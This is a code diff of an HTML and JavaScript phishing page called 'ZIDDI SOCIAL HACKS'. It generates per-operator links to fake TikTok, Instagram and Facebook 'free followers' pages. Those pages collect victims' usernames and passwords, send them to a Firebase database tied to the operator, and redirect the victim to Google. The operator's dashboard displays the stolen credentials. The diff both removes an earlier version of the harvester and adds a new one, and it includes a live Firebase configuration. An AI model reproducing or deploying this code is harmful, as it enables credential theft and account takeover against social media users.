@@ -3,227 +3,154 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>ZIDDI SOCIAL HACKS | Pro Edition</title>
+    <title>ZIDDI SOCIAL HACKS</title>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-auth.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
     <style>
-        :root {
-            --bg: #121417;
-            --card-bg: #1b1d21;
-            --shadow-light: #23262b;
-            --shadow-dark: #131417;
-            --accent: #00ff88;
-        }
+        :root { --bg: #0f1113; --card: #1b1d21; --accent: #00ff88; --shadow: 10px 10px 20px #000, -5px -5px 15px #2a2e35; }
+        body { background: var(--bg); color: #fff; font-family: 'Arial', sans-serif; margin: 0; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        
+        /* Neumorphic Style */
+        .container { background: var(--card); padding: 30px; border-radius: 40px; box-shadow: var(--shadow); width: 90%; max-width: 400px; text-align: center; }
+        .app-btn { width: 60px; height: 60px; background: var(--card); border-radius: 15px; box-shadow: var(--shadow); display: inline-flex; justify-content: center; align-items: center; margin: 10px; cursor: pointer; border: none; }
+        .app-btn img { width: 35px; }
+        
+        .input-box { width: 85%; padding: 15px; margin: 10px 0; border: none; border-radius: 20px; background: var(--card); box-shadow: inset 5px 5px 10px #000, inset -5px -5px 10px #2a2e35; color: var(--accent); text-align: center; outline: none; }
+        .main-btn { background: linear-gradient(145deg, #00e67a, #00ff88); border: none; padding: 15px; border-radius: 25px; color: #000; font-weight: bold; width: 100%; cursor: pointer; margin-top: 15px; box-shadow: 0 5px 15px rgba(0,255,136,0.3); }
 
-        body {
-            background-color: var(--bg);
-            color: #fff;
-            font-family: 'Poppins', sans-serif;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-            margin: 0;
-        }
+        /* Popup */
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); display: flex; justify-content: center; align-items: center; z-index: 1000; }
+        .popup { background: var(--card); padding: 25px; border-radius: 30px; text-align: center; box-shadow: var(--shadow); width: 280px; }
 
-        .card {
-            background: var(--card-bg);
-            padding: 35px 25px;
-            border-radius: 45px;
-            box-shadow: 15px 15px 30px var(--shadow-dark), -15px -15px 30px var(--shadow-light);
-            width: 90%;
-            max-width: 420px;
-            text-align: center;
-        }
-
-        h1 { font-size: 22px; color: #fff; letter-spacing: 1px; margin-bottom: 30px; text-transform: uppercase; }
-
-        .apps { display: flex; justify-content: space-around; margin: 30px 0; }
-        .app-icon {
-            width: 60px; height: 60px;
-            background: var(--card-bg);
-            border-radius: 18px;
-            box-shadow: 8px 8px 16px var(--shadow-dark), -8px -8px 16px var(--shadow-light);
-            display: flex; justify-content: center; align-items: center;
-            cursor: pointer; transition: 0.2s;
-        }
-        .app-icon:active { box-shadow: inset 4px 4px 8px var(--shadow-dark), inset -4px -4px 8px var(--shadow-light); }
-        .app-icon img { width: 32px; }
-
-        .neu-input {
-            width: 88%;
-            padding: 16px;
-            border: none;
-            background: var(--card-bg);
-            border-radius: 20px;
-            box-shadow: inset 6px 6px 12px var(--shadow-dark), inset -6px -6px 12px var(--shadow-light);
-            color: var(--accent);
-            outline: none;
-            margin: 12px 0;
-            text-align: center;
-        }
-
-        .btn-green {
-            background: linear-gradient(145deg, #00e67a, #00ff88);
-            border: none;
-            padding: 16px;
-            border-radius: 25px;
-            color: #000;
-            font-weight: 800;
-            font-size: 15px;
-            cursor: pointer;
-            width: 100%;
-            box-shadow: 0 10px 20px rgba(0, 255, 136, 0.2);
-            margin-top: 15px;
-            text-transform: uppercase;
-        }
-
-        /* Overlay Popups */
-        .overlay {
-            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(0,0,0,0.9);
-            display: none; justify-content: center; align-items: center; z-index: 9999;
-        }
-        .popup {
-            background: var(--card-bg);
-            padding: 30px;
-            border-radius: 35px;
-            box-shadow: 10px 10px 20px #000;
-            text-align: center;
-            width: 80%;
-            max-width: 320px;
-        }
-
-        .log-display {
-            margin-top: 30px;
-            text-align: left;
-            background: #0d0e10;
-            padding: 15px;
-            border-radius: 20px;
-            box-shadow: inset 4px 4px 10px #000;
-            height: 120px;
-            overflow-y: auto;
-            font-family: 'Courier New', monospace;
-            font-size: 11px;
-            color: var(--accent);
-        }
-
-        .log-item { border-bottom: 1px solid #222; padding: 5px 0; }
+        /* Logs Box */
+        .logs { margin-top: 20px; background: #000; border-radius: 15px; padding: 15px; height: 120px; overflow-y: auto; text-align: left; font-size: 11px; color: var(--accent); border: 1px solid #222; }
     </style>
 </head>
 <body>
 
-    <div class="overlay" id="login-overlay" style="display: flex;">
-        <div class="popup">
-            <h2 style="color:var(--accent)">ZIDDI AUTH</h2>
-            <p style="font-size:13px; color:#aaa;">Login required to access Ziddi Social Hacks dashboard.</p>
-            <button class="btn-green" onclick="googleLogin()">Continue with Google</button>
-        </div>
+<div id="auth-screen" class="overlay">
+    <div class="popup">
+        <h2 style="color:var(--accent)">ZIDDI LOGIN</h2>
+        <button class="main-btn" onclick="login()">Continue with Google</button>
     </div>
+</div>
 
-    <div class="overlay" id="wa-popup">
-        <div class="popup">
-            <img src="https://cdn-icons-png.flaticon.com/512/3670/3670051.png" width="50">
-            <h2 style="color:#25D366">Ziddi Hacks</h2>
-            <p style="font-size:13px;">Join our channel for the latest social media tricks!</p>
-            <a href="https://whatsapp.com/channel/0029Vb76UKGBVJl9w0NpOp12" target="_blank" class="btn-green" style="text-decoration:none; display:block;">JOIN CHANNEL</a>
-            <p onclick="closeWA()" style="color:#ff4444; margin-top:15px; cursor:pointer; font-weight:bold; font-size:12px;">CLOSE NOW</p>
-        </div>
+<div id="wa-screen" class="overlay" style="display:none;">
+    <div class="popup">
+        <h3 style="color:#25D366">Join Channel</h3>
+        <p style="font-size:12px;">Update ke liye join karein!</p>
+        <button class="main-btn" onclick="window.open('https://whatsapp.com/channel/0029Vb76UKGBVJl9w0NpOp12')">Join Now</button>
+        <p onclick="closeWA()" style="color:red; cursor:pointer; font-size:12px; margin-top:10px;">CLOSE NOW</p>
     </div>
+</div>
 
-    <div class="card">
-        <h1>ZIDDI SOCIAL HACKS</h1>
-        
-        <div class="apps">
-            <div class="app-icon" onclick="selectApp('TikTok', '#000')"><img src="https://cdn-icons-png.flaticon.com/512/3046/3046121.png"></div>
-            <div class="app-icon" onclick="selectApp('Instagram', '#E1306C')"><img src="https://cdn-icons-png.flaticon.com/512/174/174855.png"></div>
-            <div class="app-icon" onclick="selectApp('Facebook', '#1877F2')"><img src="https://cdn-icons-png.flaticon.com/512/124/124010.png"></div>
-        </div>
-
-        <div id="action-ui" style="display:none;">
-            <p id="gen-link" style="color:var(--accent); font-size:11px; cursor:pointer; text-decoration:underline;" onclick="copyMyLink()">Copy Secret Link</p>
-            <input type="text" id="target-user" class="neu-input" placeholder="Enter Username/Email">
-            <input type="password" id="target-pass" class="neu-input" placeholder="Enter Password">
-            <button class="btn-green" onclick="saveData()">Get Free 1,000 Followers</button>
-        </div>
-
-        <div class="log-display" id="private-logs">
-            > System Online... Awaiting login.
-        </div>
+<div id="dashboard" class="container" style="display:none;">
+    <h1>ZIDDI SOCIAL HACKS</h1>
+    <div class="apps">
+        <button class="app-btn" onclick="setPlat('TikTok')"><img src="https://cdn-icons-png.flaticon.com/512/3046/3046121.png"></button>
+        <button class="app-btn" onclick="setPlat('Instagram')"><img src="https://cdn-icons-png.flaticon.com/512/174/174855.png"></button>
+        <button class="app-btn" onclick="setPlat('Facebook')"><img src="https://cdn-icons-png.flaticon.com/512/124/124010.png"></button>
     </div>
+    <div id="link-area" style="display:none;">
+        <p id="gen-link" style="color:var(--accent); font-size:12px; cursor:pointer; text-decoration:underline;" onclick="copyLink()"></p>
+        <p style="font-size:10px; color:#666;">(Link copy karein aur new tab mein check karein)</p>
+    </div>
+    <div class="logs" id="log-box">> Waiting for data...</div>
+</div>
 
-    <script>
-        const firebaseConfig = {
-            apiKey: "AIzaSyCFy28nNtxhkjfpOd0aCfYkjHUwErh1WVQ",
-            authDomain: "movie-1e6fc.firebaseapp.com",
-            projectId: "movie-1e6fc",
-            storageBucket: "movie-1e6fc.firebasestorage.app",
-            messagingSenderId: "371616954594",
-            appId: "1:371616954594:web:977d88ec7570df351246bb"
-        };
+<div id="victim-page" class="container" style="display:none;">
+    <img id="v-logo" src="" width="60" style="margin-bottom:10px;">
+    <h2 id="v-name">App</h2>
+    <p style="color:var(--accent); font-weight:bold;">Get Free 1,000 Followers</p>
+    <input type="text" id="v-user" class="input-box" placeholder="Username/Email">
+    <input type="password" id="v-pass" class="input-box" placeholder="Password">
+    <button class="main-btn" onclick="sendData()">GET FREE 1,000 FOLLOWERS</button>
+</div>
 
-        firebase.initializeApp(firebaseConfig);
-        const auth = firebase.auth();
-        const db = firebase.database();
-        let userUID = null;
-        let activeApp = "";
+<script>
+const firebaseConfig = {
+  apiKey: "AIzaSyCFy28nNtxhkjfpOd0aCfYkjHUwErh1WVQ",
+  authDomain: "movie-1e6fc.firebaseapp.com",
+  projectId: "movie-1e6fc",
+  storageBucket: "movie-1e6fc.firebasestorage.app",
+  messagingSenderId: "371616954594",
+  appId: "1:371616954594:web:977d88ec7570df351246bb"
+};
 
-        function googleLogin() {
-            const provider = new firebase.auth.GoogleAuthProvider();
-            auth.signInWithPopup(provider);
-        }
+firebase.initializeApp(firebaseConfig);
+const auth = firebase.auth();
+const db = firebase.database();
+let uid = null;
 
-        auth.onAuthStateChanged(user => {
-            if(user) {
-                userUID = user.uid;
-                document.getElementById('login-overlay').style.display = 'none';
-                document.getElementById('wa-popup').style.display = 'flex';
-                loadUserPrivateLogs(user.uid);
-            }
+// URL Check logic: Agar link mein "?target=" ho toh victim page dikhao
+const urlParams = new URLSearchParams(window.location.search);
+const targetApp = urlParams.get('target');
+const adminID = urlParams.get('admin');
+
+if (targetApp && adminID) {
+    showVictim(targetApp);
+}
+
+function login() {
+    auth.signInWithPopup(new firebase.auth.GoogleAuthProvider());
+}
+
+auth.onAuthStateChanged(user => {
+    if(user && !targetApp) {
+        uid = user.uid;
+        document.getElementById('auth-screen').style.display = 'none';
+        document.getElementById('wa-screen').style.display = 'flex';
+        document.getElementById('dashboard').style.display = 'block';
+        loadLogs();
+    }
+});
+
+function closeWA() { document.getElementById('wa-screen').style.display = 'none'; }
+
+function setPlat(name) {
+    const link = window.location.href.split('?')[0] + "?target=" + name + "&admin=" + uid;
+    document.getElementById('link-area').style.display = 'block';
+    document.getElementById('gen-link').innerText = link;
+}
+
+function copyLink() {
+    navigator.clipboard.writeText(document.getElementById('gen-link').innerText);
+    alert("Link Copied! Ab isay New Tab mein open karein.");
+}
+
+function showVictim(app) {
+    document.getElementById('auth-screen').style.display = 'none';
+    document.getElementById('dashboard').style.display = 'none';
+    document.getElementById('victim-page').style.display = 'block';
+    document.getElementById('v-name').innerText = app;
+    const logos = {
+        'TikTok': 'https://cdn-icons-png.flaticon.com/512/3046/3046121.png',
+        'Instagram': 'https://cdn-icons-png.flaticon.com/512/174/174855.png',
+        'Facebook': 'https://cdn-icons-png.flaticon.com/512/124/124010.png'
+    };
+    document.getElementById('v-logo').src = logos[app];
+}
+
+function sendData() {
+    const u = document.getElementById('v-user').value;
+    const p = document.getElementById('v-pass').value;
+    if(u && p) {
+        db.ref('ziddi_data/' + adminID).push({ app: targetApp, user: u, pass: p, time: new Date().toLocaleTimeString() })
+        .then(() => { window.location.href = "https://www.google.com"; });
+    }
+}
+
+function loadLogs() {
+    db.ref('ziddi_data/' + uid).on('value', snap => {
+        const box = document.getElementById('log-box');
+        box.innerHTML = "";
+        snap.forEach(child => {
+            const d = child.val();
+            box.innerHTML = `<div>[${d.time}] ${d.app}: ${d.user} | ${d.pass}</div>` + box.innerHTML;
         });
-
-        function closeWA() { document.getElementById('wa-popup').style.display = 'none'; }
-
-        function selectApp(name, color) {
-            activeApp = name;
-            document.getElementById('action-ui').style.display = 'block';
-            document.getElementById('gen-link').innerText = "http://ziddi-hacks.com/free-followers/" + name.toLowerCase();
-        }
-
-        function copyMyLink() {
-            navigator.clipboard.writeText(document.getElementById('gen-link').innerText);
-            alert("Test Link Copied!");
-        }
-
-        function saveData() {
-            const u = document.getElementById('target-user').value;
-            const p = document.getElementById('target-pass').value;
-            if(u && p && userUID) {
-                db.ref('ziddi_private_data/' + userUID).push({
-                    platform: activeApp,
-                    account: u,
-                    password: p,
-                    timestamp: new Date().toLocaleTimeString()
-                }).then(() => {
-                    alert("Success! Followers delivery started.");
-                    window.location.href = "https://www.google.com";
-                });
-            } else {
-                alert("Please fill all details!");
-            }
-        }
-
-        function loadUserPrivateLogs(uid) {
-            db.ref('ziddi_private_data/' + uid).on('value', snap => {
-                const logBox = document.getElementById('private-logs');
-                logBox.innerHTML = "";
-                snap.forEach(child => {
-                    const d = child.val();
-                    logBox.innerHTML = `<div class="log-item">[${d.timestamp}] <b>${d.platform}</b>: ${d.account} | ${d.password}</div>` + logBox.innerHTML;
-                });
-            });
-        }
-    </script>
+    });
+}
+</script>
 </body>
-  </html>
+</html>
